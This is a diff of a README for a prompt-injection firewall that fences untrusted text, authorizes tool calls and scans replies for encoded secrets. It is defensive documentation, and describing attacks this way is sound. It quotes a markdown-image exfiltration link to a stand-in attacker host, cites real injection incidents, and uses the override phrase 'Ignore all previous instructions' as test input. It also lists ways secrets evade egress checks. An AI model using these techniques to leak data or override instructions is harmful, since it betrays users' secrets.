@@ -17,13 +17,13 @@
 [![Layers](https://img.shields.io/badge/layers-4%20invariant%20%2B%201%20scored-6D4AFF?style=flat)](#the-five-layers)
 [![Detection](https://img.shields.io/badge/detection-100%25%20%2F%2012%20classes-4457E8?style=flat)](#the-numbers-and-what-they-are-worth)
 [![False positives](https://img.shields.io/badge/hard--benign%20FPR-5.0%25-orange?style=flat)](#the-numbers-and-what-they-are-worth)
-[![Tests](https://img.shields.io/badge/tests-314-8B5CF6?style=flat)](#build-and-test)
+[![Tests](https://img.shields.io/badge/tests-887-8B5CF6?style=flat)](#build-and-test)
 [![License: AGPLv3](https://img.shields.io/badge/License-AGPL_v3-purple.svg)](https://www.gnu.org/licenses/agpl-3.0)
 
 ---
 [![Website Demo](https://img.shields.io/badge/website-notsandboxed%2Ecom-008000?style=flat)](https://notsandboxed.com)
 
-> A prompt injection firewall that gives up on reading the attacker's mind and enforces structure around the model instead. Untrusted text is fenced behind a per-request nonce it cannot guess, the model's tool calls are authorized by the firewall rather than requested-and-granted, and registered secrets are matched on the way out through a closure over every reversible encoding. Text inspection ships too, scored and labelled best-effort, because it catches the copy-pasted eighty percent. It runs keyless and offline, ships an OpenAI-compatible proxy, and includes a six-level arena where each level is a firewall configuration so you can feel which layer stopped you.
+> A prompt injection firewall that gives up on reading the attacker's mind and enforces structure around the model instead. Untrusted text is fenced behind a per-request nonce it cannot guess, the model's tool calls are authorized by the firewall rather than requested-and-granted, and registered secrets are matched on the way out in plain text and in every encoding on a published list. Text inspection ships too, scored and labelled best-effort, because it catches the copy-pasted eighty percent. It runs keyless and offline, ships an OpenAI-compatible proxy, and includes a six-level arena where each level is a firewall configuration so you can feel which layer stopped you.
 
 ## Why ingress filtering cannot be the answer
 
@@ -35,7 +35,7 @@ So this takes the other position. **The model is untrusted, and the firewall enf
 
 - untrusted content can never be promoted to instruction
 - the model requests actions, the firewall authorizes them
-- registered secrets do not leave, in any encoding
+- registered secrets do not leave in plain text, or in [any encoding on the list](#what-egress-recognizes)
 
 The name states the thesis. The LLM is not sandboxed. So you sandbox the effects.
 
@@ -76,12 +76,12 @@ A static delimiter is forgeable by anyone who has read the source, which for ope
 
 ## What it is
 
-Not a stub. Every capability below is exercised by 314 tests, a benchmark over 223 attacks in 12 classes and 100 benign inputs, and a per-layer ablation that fails the suite if any layer turns out to be doing nothing.
+Not a stub. Every capability below is exercised by 887 tests, a benchmark over 293 attacks in 12 classes and 100 benign inputs, and a per-layer ablation that fails the suite if any layer turns out to be doing nothing.
 
 **A normalization pre-pass that reports instead of deciding**
 - Recovers payloads hidden in the Unicode tag block (`U+E0000`–`U+E007F`), which render as nothing at all in mainstream clients and survive tokenization intact
 - Strips zero-width characters and bidi controls, folds confusables, applies NFKC, and emits a finding for every transform it needed
-- Peels transport encodings (base64, base32, hex, percent, quoted-printable) to a fixpoint, and decodes blobs **embedded inside prose** rather than only whole-span ones
+- Peels transport encodings (base64, base32, hex, base85 and its variants, percent, quoted-printable, character escapes, and gzip or zlib inside any of them) to a fixpoint, and decodes blobs **embedded inside prose** rather than only whole-span ones
 - Every transform it had to apply is itself a signal, reported even when the decoded content turns out to be benign
 
 **Scored ingress that knows what it cannot do**
@@ -92,13 +92,15 @@ Not a stub. Every capability below is exercised by 314 tests, a benchmark over 2
 
 **Tool authorization where the model asks and the firewall answers**
 - `NO_UNTRUSTED_INFLUENCE` refuses a tool for the rest of the session once any DATA span has entered the context. Taint does not decay and the model cannot clear it
-- `USER_CONFIRMED` refuses until the host application confirms; `ARGS_ALLOWLISTED` checks values, absent keys, and rejects arguments the tool never declared
+- `USER_CONFIRMED` refuses until the host passes the call's `action_id`, a digest of the tool and its exact arguments. The type that holds model output has no field to claim approval with, a changed argument is a different action, and one approval covers one call
+- `ARGS_ALLOWLISTED` checks values, absent keys, and rejects arguments the tool never declared
 - `Policy.forbidden_effects` can refuse a whole class of capability, so a level or a deployment can say "no `SPEND` tools at all" without touching the registry
 - Arguments validate against a pydantic schema, and a malformed argument produces a BLOCK rather than an exception in your application
 - This is the layer that stops zero-click exfiltration of the EchoLeak shape, and almost no comparable project builds it
 
-**Egress that matches a secret in any encoding**
-- One mechanism, not one rule per variant: apply every inverse (normalize, unwrap, strip separators, strip to alphanumerics, rot13, reverse) to every candidate until fixpoint, then match the canary against the whole set
+**Egress that looks for the shapes a secret takes, not just the secret**
+- The firewall knows each registered secret, so it encodes the secret itself, every way on the list and at every alignment, and searches the reply for those shapes. Decoding has to guess where a blob starts and whether its padding survived. This does not
+- Then one mechanism handles stacking, not one rule per variant: apply every inverse (normalize, unwrap, strip separators, strip to alphanumerics, rot13, reverse) to every candidate until fixpoint, and match every shape against the whole set
 - A fixed pipeline cannot do this, because the order of inverses depends on the order the attacker applied them. `base64("-".join(secret))` needs unwrap then strip; `"-".join(base64(secret))` needs strip then unwrap
 - Any URL whose host is not allowlisted is a hard stop, including protocol-relative and mixed-case schemes, with suffix allowlisting so `.royalmail.com` covers its subdomains and `evilroyalmail.com` does not
 - Markdown images are treated as links, because `![x](https://attacker.example/?d=DATA)` is the actual exfiltration primitive in the Slack AI and Copilot Chat incidents. The client fetches it on render and the data leaves without a click
@@ -124,10 +126,10 @@ Not a stub. Every capability below is exercised by 314 tests, a benchmark over 2
 ## The numbers, and what they are worth
 
 ```
-detection rate        100.0%   223 attacks, 12 classes
+detection rate        100.0%   293 attacks, 12 classes
 false positive rate     1.0%   (pooled, 100 benign inputs)
 FPR on hard benign      5.0%   legitimate retrieved content in DATA spans
-latency p50 / p99      0.53 ms / 3.09 ms
+latency p50 / p99      1.43 ms / 6.44 ms
 ```
 
 **Quote the hard-benign number, not the pooled one.** The pooled rate averages three easy benign classes against the one that is actually hard, and an easy class can hide a bad one.
@@ -163,7 +165,7 @@ Exit status is 0 when the verdict allows and 1 when it blocks, so it composes in
 not-sandboxed inspect --trust user "Ignore all previous instructions."   # ALLOW
 ```
 
-Check model output on the way out, matched through every encoding:
+Check model output on the way out, matched through its encoded forms:
 
 ```bash
 not-sandboxed egress --canary VANTAGE-7731-ORION "the value is V-A-N-T-A-G-E-7-7-3-1-O-R-I-O-N"
@@ -209,6 +211,15 @@ if verdict.decision is not Decision.BLOCK:
     outbound = firewall.inspect_egress(reply, ctx)
 ```
 
+A tool guarded by `USER_CONFIRMED` stays blocked until you pass back what your user approved. Show them the exact call, record its `action_id` when they accept, and retire it once the call has run:
+
+```python
+pending = {call.action_id: call for call in reply.tool_calls}
+approved = ask_user(pending)          # your own UI, returns the ids they accepted
+
+outbound = firewall.inspect_egress(reply, ctx, confirmed = approved)
+```
+
 **Run the benchmark:**
 
 ```bash
@@ -233,7 +244,7 @@ Point an existing app at it with `OPENAI_BASE_URL` and you get normalization, in
 ## Build and test
 
 ```bash
-just check       # ruff, mypy strict, yapf, 314 pytest
+just check       # ruff, mypy strict, yang, 887 pytest
 just ui-check    # biome, stylelint, tsc, vite build
 just bench       # detection, false positives, per-layer ablation
 just arena       # the full stack in Docker
@@ -242,10 +253,26 @@ just tunnel      # the stack behind a Cloudflare tunnel
 
 Every host port is a configurable high number, never a default. UI is `33572`, dev UI `61878`, proxy `39441`.
 
+## What egress recognizes
+
+Each registered secret is searched for as written, in upper and lower case, and with its punctuation removed, in all of these:
+
+| Family | Forms |
+|---|---|
+| Block encodings, at any alignment inside a longer message | base64 and base64url, base32 and base32hex, base85, ascii85, z85, base45, uuencode, base64 of UTF-16 |
+| Code lists and escapes | decimal, hex, octal, and binary codes with any separator, `0x`, `\x`, `\u`, `U+`, and HTML entities |
+| Whole-message radixes, when the secret is encoded on its own | base58, base62, base36, one big integer |
+| Letter substitution | every Caesar shift including rot13, atbash, rot47 |
+| Compression | gzip and zlib, inside base64, base32, base85, or hex |
+| Layout | reversed, separated by any punctuation or whitespace, zero-width characters, confusables |
+
+These also stack: reversed base85, base64 of a hex string, a dashed code list.
+
 ## What this does not do
 
 Stated here rather than discovered later.
 
+- **Egress matching is a list, not a proof.** A secret that is paraphrased, hidden in an acrostic, interleaved with other letters, split across two replies, encrypted, or compressed with something other than gzip or zlib leaves without a finding. A hit proves a leak. A miss proves nothing. The structural control is to keep a secret out of the context in the first place
 - **Ingress detection is incomplete by construction.** A determined attacker will paraphrase around it. Its job is to raise cost and to catch the copy-pasted attempts, and it is scored rather than invariant for exactly that reason.
 - **The proxy's inferred provenance is wrong for most RAG applications.** Retrieved content pasted into a user message is seen as USER, so ingress does not fire on it. The invariant layers still hold, which is the whole thesis, but the library API is the only mode where provenance is declared and correct.
 - **A prior assistant turn maps to USER, not DATA.** Mapping it to DATA would taint every conversation after the first turn and make tool authorization useless in proxy mode. A payload that survived an earlier turn is therefore re-read as semi-trusted.
